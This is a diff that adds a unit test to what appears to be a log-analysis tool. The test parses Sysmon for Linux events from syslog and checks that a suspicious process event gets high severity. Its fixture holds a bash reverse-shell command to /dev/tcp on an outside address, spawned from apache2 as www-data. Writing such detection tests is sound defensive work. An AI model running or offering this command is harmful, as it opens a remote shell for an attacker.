@@ -794,5 +794,22 @@ class WebLogsWithoutTheirHeader(unittest.TestCase):
         self.assertEqual(("secure-access-firewall-csv", "10.0.0.5", "10.0.1.9", "22"), (summary["format"], n["src_ip"], n["dst_ip"], n["dst_port"]))
 
 
+class SysmonForLinuxThroughSyslog(unittest.TestCase):
+    """/var/log/syslog of a machine with Sysmon for Linux: the start of a syslog line, then the event as XML."""
+
+    def test_the_event_is_read_and_the_other_lines_stay(self):
+        event = ('2026-10-22T13:30:02.752607+00:00 web1 sysmon: <Event><System><Provider Name="Linux-Sysmon" Guid="{ff032593-a8d3-4f13-b0d6-01fc615a0f97}"/><EventID>1</EventID>'
+                 '<TimeCreated SystemTime="2026-10-22T13:30:02.752496000Z"/><Channel>Linux-Sysmon/Operational</Channel><Computer>web1</Computer></System><EventData>'
+                 '<Data Name="Image">/usr/bin/bash</Data><Data Name="CommandLine">bash -i &gt;&amp; /dev/tcp/203.0.113.9/443 0&gt;&amp;1</Data><Data Name="User">www-data</Data>'
+                 '<Data Name="ParentImage">/usr/sbin/apache2</Data></EventData></Event>')
+        text = "\n".join([event, "2026-10-22T13:30:03.000000+00:00 web1 CRON[77]: (root) CMD (run-parts /etc/cron.hourly)", event])
+        rows, summary = X._read_piece("c", "syslog", text, lambda *a, **k: None, use_model=False)
+        seen = [r["n"] for r in rows if r["n"].get("cmdline")]
+        self.assertEqual(2, len(seen))
+        self.assertEqual(("bash -i >& /dev/tcp/203.0.113.9/443 0>&1", "www-data", "web1"), tuple(seen[0].get(k) for k in ("cmdline", "user", "host")))
+        self.assertIn(seen[0].get("severity"), ("high", "critical"))
+        self.assertTrue(any("CRON" in str(r["raw"]) for r in rows))
+
+
 if __name__ == "__main__":
     unittest.main()
